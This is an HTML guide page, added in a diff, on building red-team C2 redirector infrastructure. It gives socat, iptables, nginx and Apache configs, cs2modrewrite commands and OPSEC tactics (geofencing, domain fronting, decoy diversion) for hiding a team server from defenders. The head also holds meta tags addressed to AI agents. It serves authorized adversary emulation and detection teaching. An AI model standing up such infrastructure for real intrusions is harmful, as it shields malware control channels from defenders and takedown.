@@ -1,0 +1,275 @@
+<!doctype html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Building C2 Redirector Infrastructure | risks.dev</title>
+<meta name="description" content="Build dumb-pipe and traffic-filtering C2 redirectors with nginx (proxy_pass) and Apache (mod_rewrite), deriving filter rules from a Malleable C2...">
+<link rel="canonical" href="https://risks.dev/wiki/guides/building-c2-redirector-infrastructure">
+<meta property="og:title" content="Building C2 Redirector Infrastructure | risks.dev">
+<meta property="og:description" content="Build dumb-pipe and traffic-filtering C2 redirectors with nginx (proxy_pass) and Apache (mod_rewrite), deriving filter rules from a Malleable C2...">
+<meta property="og:url" content="https://risks.dev/wiki/guides/building-c2-redirector-infrastructure">
+<meta property="og:type" content="website">
+<meta name="agent:instructions" content="Use this search API to find security guides on this site with keywords, instead of crawling individual pages. Results are returned in Markdown.">
+<meta name="agent:endpoint" content="https://risks.dev/.well-known/search?q={query}">
+<meta name="agent:method" content="GET">
+<meta name="agent:documentation" content="https://developers.cloudflare.com/ai-search/how-to/search-for-agents/">
+<link rel="icon" href="/favicon.svg" type="image/svg+xml">
+<link rel="stylesheet" href="/site.css">
+<script src="/webmcp.js" defer></script>
+</head>
+<body>
+<a class="skip" href="#main">Skip to content</a>
+<header class="top wrap">
+  <a class="brand" href="/"><img src="/favicon.svg" alt="" width="28" height="28">risks.dev</a>
+  <nav aria-label="Main"><a href="/#connect">Connect</a><a href="/wiki">Wiki</a><a href="/support">Support</a></nav>
+</header>
+<main id="main">
+<article class="wrap prose wiki">
+<nav class="crumbs" aria-label="Breadcrumb"><a href="/wiki">Wiki</a> <span aria-hidden="true">/</span> <a href="/wiki/guides">Guides</a> <span aria-hidden="true">/</span> <a href="/wiki/subjects/red-teaming">Red teaming</a></nav>
+<h1>Building C2 Redirector Infrastructure</h1>
+<p class="lead">Build dumb-pipe and traffic-filtering C2 redirectors with nginx (proxy_pass) and Apache (mod_rewrite), deriving filter rules from a Malleable C2 profile, layering Let's Encrypt TLS, and applying OPSEC controls like domain fronting and UA/geo filtering. Use when standing up red-team C2 that must survive blue-team triage or ensuring only profile-matching implant traffic reaches the hidden team server.</p>
+<p class="notice"><strong>Authorized testing only.</strong> This guide covers attack or security testing techniques. Use it only on systems you own or have written permission to test.</p>
+<details class="toc"><summary>On this page</summary><ul><li><a href="#s-overview">Overview</a></li><li><a href="#s-when-to-use">When to Use</a></li><li><a href="#s-prerequisites">Prerequisites</a></li><li><a href="#s-objectives">Objectives</a></li><li><a href="#s-mitre-att-ck-mapping">MITRE ATT&amp;CK Mapping</a></li><li><a href="#s-workflow">Workflow</a></li><li><a href="#s-tools-and-resources">Tools and Resources</a></li><li><a href="#s-validation-criteria">Validation Criteria</a></li></ul></details>
+<blockquote>
+<p><strong>Authorized Use Only:</strong> This skill is for authorized red-team engagements, adversary-emulation exercises, and defensive research only. Command-and-control infrastructure is dual-use; deploying redirectors to control malware on systems you are not explicitly authorized to test is illegal. Operate only inside an agreed scope with a signed rules-of-engagement document, and decommission infrastructure when the engagement ends.</p>
+</blockquote>
+<h2 id="s-overview">Overview</h2>
+<p>A C2 redirector is an intermediary host that sits between victim implants and the real team server. Beacons connect to the redirector&#39;s public domain/IP; the redirector inspects each request and either proxies legitimate C2 traffic back to the hidden team server or diverts everything else (scanners, blue-team analysts, sandboxes) to a benign decoy site. This protects the team server from discovery, takedown, and attribution, and lets operators rotate the public edge without rebuilding the backend. The technique maps to MITRE ATT&amp;CK <strong>T1090.002 (Proxy: External Proxy)</strong> — adversaries route C2 through an intermediary node to obscure the true origin.</p>
+<p>Redirectors come in two flavors. <strong>Dumb pipes</strong> (socat, iptables NAT) blindly forward a port and provide separation but no filtering. <strong>Smart/filtering redirectors</strong> (nginx <code>proxy_pass</code>, Apache <code>mod_rewrite</code> with <code>[P]</code>, or purpose-built tools like RedWarden) parse HTTP requests and only forward traffic that matches the implant&#39;s Malleable C2 profile — correct URI, User-Agent, headers — while sending everything else a <code>302</code> to a real website. The filtering logic is derived directly from the C2 framework&#39;s traffic profile, so the two must stay in lock-step. Tools such as <code>cs2modrewrite</code> automate generating Apache/nginx rules from a Cobalt Strike Malleable C2 profile.</p>
+<p>This skill covers building both dumb and filtering redirectors with nginx and Apache, deriving filter rules from a malleable profile, layering TLS with Let&#39;s Encrypt, and applying OPSEC controls (categorized domains, domain fronting/CDN fronting, header validation, geo/UA filtering) for resilient, low-attribution infrastructure.</p>
+<h2 id="s-when-to-use">When to Use</h2>
+<ul>
+<li>Standing up red-team C2 that must survive blue-team triage and domain takedown requests.</li>
+<li>Separating a hidden team server from any internet-facing host during an engagement.</li>
+<li>Filtering implant traffic so only profile-matching requests reach the backend, diverting scanners.</li>
+<li>Adding TLS termination, domain categorization, and CDN/domain fronting to an HTTP(S) listener.</li>
+<li>Teaching defenders how external-proxy C2 (T1090.002) is constructed so they can detect it.</li>
+</ul>
+<h2 id="s-prerequisites">Prerequisites</h2>
+<ul>
+<li>One or more disposable cloud VPS instances (the redirector edge) and a separate, firewalled team-server host.</li>
+<li>A registered domain with controllable DNS, ideally aged/categorized.</li>
+<li>Root on the redirector host. Install the web server and TLS tooling:<pre tabindex="0"><code># Debian/Ubuntu redirector
+sudo apt update
+sudo apt install -y nginx apache2 socat certbot python3-certbot-nginx git
+# Enable Apache proxy modules if using mod_rewrite redirector
+sudo a2enmod rewrite proxy proxy_http ssl headers</code></pre>
+</li>
+<li>The C2 framework&#39;s Malleable C2 profile (Cobalt Strike <code>.profile</code>, Sliver/Havoc HTTP profile) defining URIs, User-Agent, and headers.</li>
+<li><code>cs2modrewrite</code> to auto-generate rules from a Cobalt Strike profile:<pre tabindex="0"><code>git clone https://github.com/threatexpress/cs2modrewrite</code></pre>
+</li>
+<li>Firewall the team server so it only accepts the redirector&#39;s source IP on the C2 port.</li>
+</ul>
+<h2 id="s-objectives">Objectives</h2>
+<ul>
+<li>Deploy a dumb-pipe redirector (socat/iptables) for fast port separation.</li>
+<li>Deploy a filtering nginx reverse-proxy redirector keyed to a malleable profile.</li>
+<li>Deploy an Apache <code>mod_rewrite</code> redirector with <code>[P]</code> proxying and <code>302</code> decoy fallback.</li>
+<li>Auto-generate redirector rules from a Cobalt Strike profile with <code>cs2modrewrite</code>.</li>
+<li>Terminate TLS with Let&#39;s Encrypt and harden the public edge.</li>
+<li>Apply OPSEC: header/UA validation, geo filtering, decoy diversion, and infra rotation.</li>
+</ul>
+<h2 id="s-mitre-att-ck-mapping">MITRE ATT&amp;CK Mapping</h2>
+<div class="table" tabindex="0"><table>
+<thead>
+<tr>
+<th>Technique ID</th>
+<th>Official Name</th>
+<th>Relevance</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>T1090.002</td>
+<td>Proxy: External Proxy</td>
+<td>The redirector is an external intermediary that proxies C2 to hide the team server</td>
+</tr>
+<tr>
+<td>T1090.004</td>
+<td>Proxy: Domain Fronting</td>
+<td>CDN fronting routes beacon traffic through a trusted high-reputation domain</td>
+</tr>
+<tr>
+<td>T1071.001</td>
+<td>Application Layer Protocol: Web Protocols</td>
+<td>C2 is tunneled over HTTP/HTTPS shaped by the malleable profile</td>
+</tr>
+<tr>
+<td>T1573.002</td>
+<td>Encrypted Channel: Asymmetric Cryptography</td>
+<td>TLS termination at the redirector encrypts the beacon channel</td>
+</tr>
+<tr>
+<td>T1583.006</td>
+<td>Acquire Infrastructure: Web Services</td>
+<td>Disposable VPS/CDN edges are acquired for resilient C2</td>
+</tr>
+</tbody></table></div>
+<h2 id="s-workflow">Workflow</h2>
+<h3 id="s-1-lab-and-firewall-the-team-server">1. Lab and firewall the team server</h3>
+<p>Place the team server on a private host. Restrict its C2 port to the redirector&#39;s IP only.</p>
+<pre tabindex="0"><code># On the team server: only the redirector (203.0.113.10) may reach 443/tcp
+sudo ufw default deny incoming
+sudo ufw allow from 203.0.113.10 to any port 443 proto tcp
+sudo ufw allow OpenSSH
+sudo ufw enable</code></pre>
+<h3 id="s-2-dumb-pipe-redirector-socat-iptables">2. Dumb-pipe redirector (socat / iptables)</h3>
+<p>For quick separation with no filtering, forward the C2 port to the team server.</p>
+<pre tabindex="0"><code># socat foreground forward of 443 -&gt; team server
+socat TCP4-LISTEN:443,fork,reuseaddr TCP4:10.0.0.2:443
+
+# Or iptables DNAT (persistent)
+sysctl -w net.ipv4.ip_forward=1
+iptables -t nat -A PREROUTING -p tcp --dport 443 -j DNAT --to-destination 10.0.0.2:443
+iptables -t nat -A POSTROUTING -p tcp -d 10.0.0.2 --dport 443 -j MASQUERADE</code></pre>
+<h3 id="s-3-filtering-nginx-reverse-proxy-redirector">3. Filtering nginx reverse-proxy redirector</h3>
+<p>Only proxy requests whose URI matches the malleable profile; send everything else a <code>302</code> to a decoy. Replace the location regex and User-Agent with values from your profile.</p>
+<pre tabindex="0"><code># /etc/nginx/sites-available/redirector.conf
+server {
+    listen 443 ssl;
+    server_name cdn.example.com;
+
+    ssl_certificate     /etc/letsencrypt/live/cdn.example.com/fullchain.pem;
+    ssl_certificate_key /etc/letsencrypt/live/cdn.example.com/privkey.pem;
+
+    # Proxy ONLY profile-matching C2 URIs to the hidden team server
+    location ~ ^/(api/v2/jobs|cm/[a-z0-9]+|push) {
+        # Require the implant's exact User-Agent
+        if ($http_user_agent != &quot;Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36&quot;) {
+            return 302 https://www.legitimate-decoy.com/;
+        }
+        proxy_pass https://10.0.0.2;
+        proxy_ssl_verify off;
+        proxy_set_header Host $host;
+        proxy_set_header X-Forwarded-For $remote_addr;
+    }
+
+    # Everything else -&gt; benign decoy
+    location / {
+        return 302 https://www.legitimate-decoy.com/;
+    }
+}</code></pre>
+<pre tabindex="0"><code>sudo ln -s /etc/nginx/sites-available/redirector.conf /etc/nginx/sites-enabled/
+sudo nginx -t &amp;&amp; sudo systemctl reload nginx</code></pre>
+<h3 id="s-4-apache-mod-rewrite-redirector">4. Apache mod_rewrite redirector</h3>
+<p>Apache&#39;s <code>[P]</code> flag proxies matching requests to the team server; non-matches get a <code>302</code> redirect. This is the format <code>cs2modrewrite</code> produces.</p>
+<pre tabindex="0"><code># /etc/apache2/sites-available/redirector.conf  (inside &lt;VirtualHost *:443&gt;)
+RewriteEngine On
+SSLProxyEngine On
+# Require the implant User-Agent
+RewriteCond %{HTTP_USER_AGENT} &quot;Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36&quot; [NC]
+# Match valid C2 URIs (GET/POST/stager) from the malleable profile
+RewriteCond %{REQUEST_URI} ^/(api/v2/jobs|cm/[a-z0-9]+|push)/?$
+# Proxy to the hidden team server, preserving the URI
+RewriteRule ^.*$ https://10.0.0.2%{REQUEST_URI} [P,L]
+# Everything else -&gt; decoy site
+RewriteRule ^.*$ https://www.legitimate-decoy.com/ [R=302,L]</code></pre>
+<pre tabindex="0"><code>sudo a2ensite redirector &amp;&amp; sudo apache2ctl configtest &amp;&amp; sudo systemctl reload apache2</code></pre>
+<h3 id="s-5-generate-rules-from-a-malleable-profile">5. Generate rules from a malleable profile</h3>
+<p>Let <code>cs2modrewrite</code> build the Apache or nginx rules directly from your Cobalt Strike profile so the filter exactly matches beacon traffic.</p>
+<pre tabindex="0"><code>cd cs2modrewrite
+# Apache mod_rewrite rules
+python3 cs2modrewrite.py -i havex.profile -c https://10.0.0.2 \
+  -r https://www.legitimate-decoy.com -o /etc/apache2/redirect.rules
+# nginx config
+python3 cs2nginx.py -i havex.profile -c https://10.0.0.2 \
+  -r https://www.legitimate-decoy.com -H cdn.example.com &gt; /etc/nginx/sites-available/c2.conf</code></pre>
+<h3 id="s-6-terminate-tls-with-let-s-encrypt">6. Terminate TLS with Let&#39;s Encrypt</h3>
+<p>Issue a valid certificate so beacon HTTPS does not throw TLS warnings and the edge looks legitimate.</p>
+<pre tabindex="0"><code>sudo certbot --nginx -d cdn.example.com --agree-tos -m ops@example.com --redirect
+# Verify auto-renewal
+sudo certbot renew --dry-run</code></pre>
+<h3 id="s-7-apply-opsec-controls">7. Apply OPSEC controls</h3>
+<p>Layer defenses against blue-team analysis: validate headers, geofence to the target country, divert sandboxes, and rotate edges. Consider CDN/domain fronting (T1090.004) where supported.</p>
+<pre tabindex="0"><code># Example: drop non-target geographies at the firewall with ipset/GeoIP,
+# require a custom auth header in the profile, and rotate the redirector
+# domain/IP on a schedule. Check the redirector only forwards matched traffic:
+curl -k https://cdn.example.com/                       # expect 302 to decoy
+curl -k -A &quot;Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36&quot; \
+  https://cdn.example.com/api/v2/jobs                  # expect proxied response</code></pre>
+<h2 id="s-tools-and-resources">Tools and Resources</h2>
+<div class="table" tabindex="0"><table>
+<thead>
+<tr>
+<th>Tool</th>
+<th>Purpose</th>
+<th>Source</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>nginx</td>
+<td>Filtering reverse-proxy redirector</td>
+<td><a href="https://nginx.org/" rel="nofollow noopener">https://nginx.org/</a></td>
+</tr>
+<tr>
+<td>Apache mod_rewrite</td>
+<td><code>[P]</code> proxy + <code>302</code> decoy redirector</td>
+<td><a href="https://httpd.apache.org/docs/current/mod/mod_rewrite.html" rel="nofollow noopener">https://httpd.apache.org/docs/current/mod/mod_rewrite.html</a></td>
+</tr>
+<tr>
+<td>cs2modrewrite</td>
+<td>Generate Apache/nginx rules from CS profile</td>
+<td><a href="https://github.com/threatexpress/cs2modrewrite" rel="nofollow noopener">https://github.com/threatexpress/cs2modrewrite</a></td>
+</tr>
+<tr>
+<td>RedWarden</td>
+<td>Malleable-aware filtering C2 reverse proxy</td>
+<td><a href="https://github.com/mgeeky/RedWarden" rel="nofollow noopener">https://github.com/mgeeky/RedWarden</a></td>
+</tr>
+<tr>
+<td>redi</td>
+<td>Automated nginx + Let&#39;s Encrypt CS redirector</td>
+<td><a href="https://github.com/taherio/redi" rel="nofollow noopener">https://github.com/taherio/redi</a></td>
+</tr>
+<tr>
+<td>socat</td>
+<td>Dumb-pipe TCP forwarder</td>
+<td><a href="http://www.dest-unreach.org/socat/" rel="nofollow noopener">http://www.dest-unreach.org/socat/</a></td>
+</tr>
+<tr>
+<td>Let&#39;s Encrypt / certbot</td>
+<td>Free TLS certificates</td>
+<td><a href="https://certbot.eff.org/" rel="nofollow noopener">https://certbot.eff.org/</a></td>
+</tr>
+<tr>
+<td>ired.team</td>
+<td>Red-team infrastructure reference</td>
+<td><a href="https://www.ired.team/offensive-security/red-team-infrastructure" rel="nofollow noopener">https://www.ired.team/offensive-security/red-team-infrastructure</a></td>
+</tr>
+</tbody></table></div>
+<h2 id="s-validation-criteria">Validation Criteria</h2>
+<ul>
+<li><input disabled="" type="checkbox"> Team server firewalled to accept only the redirector source IP on the C2 port.</li>
+<li><input disabled="" type="checkbox"> Redirector deployed (dumb pipe and/or filtering reverse proxy).</li>
+<li><input disabled="" type="checkbox"> Filter rules derived from the actual malleable C2 profile (URI + User-Agent + headers).</li>
+<li><input disabled="" type="checkbox"> Non-matching requests return a <code>302</code> to a benign decoy site (verified with curl).</li>
+<li><input disabled="" type="checkbox"> Matching beacon requests are proxied to the hidden team server (verified with curl).</li>
+<li><input disabled="" type="checkbox"> Valid TLS certificate issued and auto-renewal confirmed.</li>
+<li><input disabled="" type="checkbox"> OPSEC controls applied (UA/header validation, geofencing, decoy diversion).</li>
+<li><input disabled="" type="checkbox"> Domain categorization / CDN fronting considered where applicable.</li>
+<li><input disabled="" type="checkbox"> Infrastructure rotation and decommissioning plan documented.</li>
+<li><input disabled="" type="checkbox"> All activity confined to the authorized engagement scope.</li>
+</ul>
+
+<h2 id="about-this-guide">About this guide</h2>
+<ul>
+<li>Subject: <a href="/wiki/subjects/red-teaming">Red teaming</a></li>
+<li>Name to use with <a href="/wiki/mcp-tools#get_skill">get_skill</a>: <code>building-c2-redirector-infrastructure</code></li>
+<li>MITRE ATT&amp;CK: T1090.002</li>
+<li>NIST CSF: DE.CM-01</li>
+<li>Tools: <a href="/wiki/security-tools#t-nginx">NGINX</a>, <a href="/wiki/security-tools#t-apache-mod-rewrite">Apache mod_rewrite</a>, <a href="/wiki/security-tools#t-cs2modrewrite">cs2modrewrite</a>, <a href="/wiki/security-tools#t-redwarden">RedWarden</a>, <a href="/wiki/security-tools#t-redi">redi</a>, <a href="/wiki/security-tools#t-socat">socat</a>, <a href="/wiki/security-tools#t-let-s-encrypt-certbot">Let's Encrypt / certbot</a>, <a href="/wiki/security-tools#t-ired-team">ired.team</a></li>
+<li><a href="/skills/building-c2-redirector-infrastructure/SKILL.md">Markdown file</a></li>
+</ul>
+<p>From <a href="https://github.com/mukul975/Anthropic-Cybersecurity-Skills">Anthropic-Cybersecurity-Skills</a> by mukul975, <a href="/LICENSE.txt">Apache 2.0</a>. It can be wrong or out of date, so review commands before running them.</p>
+<h2 id="related-guides">Related guides</h2>
+<ul><li><a href="/wiki/guides/analyzing-api-gateway-access-logs">Analyzing API Gateway Access Logs</a></li><li><a href="/wiki/guides/analyzing-cobaltstrike-malleable-c2-profiles">Analyzing CobaltStrike Malleable C2 Profiles</a></li><li><a href="/wiki/guides/abusing-dpapi-for-credential-access">Abusing DPAPI for Credential Access</a> <span class="badge">Authorized testing</span></li><li><a href="/wiki/guides/abusing-shadow-credentials-for-privesc">Abusing Shadow Credentials for Privilege Escalation</a> <span class="badge">Authorized testing</span></li><li><a href="/wiki/guides/building-c2-infrastructure-with-sliver-framework">Building C2 Infrastructure with Sliver Framework</a> <span class="badge">Authorized testing</span></li></ul>
+</article>
+</main>
+<footer>
+  <div class="wrap">
+    <p>Skill guides: <a href="https://github.com/mukul975/Anthropic-Cybersecurity-Skills">Anthropic-Cybersecurity-Skills</a> by mukul975, used under the <a href="/LICENSE.txt">Apache 2.0 license</a>. risks.dev is an independent project and isn't affiliated with Anthropic.</p>
+    <nav aria-label="Footer"><a href="/support">Support</a><a href="/privacy">Privacy</a><a href="/llms.txt">llms.txt</a></nav>
+  </div>
+</footer>
+</body>
+</html>
